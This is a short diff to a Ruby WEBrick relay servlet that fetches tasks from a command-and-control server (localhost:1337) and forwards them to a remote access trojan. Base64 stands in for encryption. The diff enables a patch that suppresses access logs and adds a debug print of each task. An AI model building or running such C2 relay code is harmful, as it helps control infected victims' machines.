@@ -4,13 +4,13 @@ require 'webrick'
 include WEBrick
 
 #Uncomment the following patch to reduce console logs
-#module WEBrick
-#  class HTTPServer
-#    def access_log(a, b, c)
-#      nil
-#    end
-#  end
-#end
+module WEBrick
+  class HTTPServer
+    def access_log(a, b, c)
+      nil
+    end
+  end
+end
 
 #define a simple "Encryption" scheme. Base64 is used for testing
 class Crypto
@@ -37,6 +37,7 @@ class RestServlet < HTTPServlet::AbstractServlet
     #get task from C2
     uri = URI("http://localhost:1337/rats/#{rat}/get_task")
     task = Net::HTTP.get_response(uri)
+    puts task.body
     #send RAT the encrypted instruction
     res.body = @crypto.enc(task.body)
   end
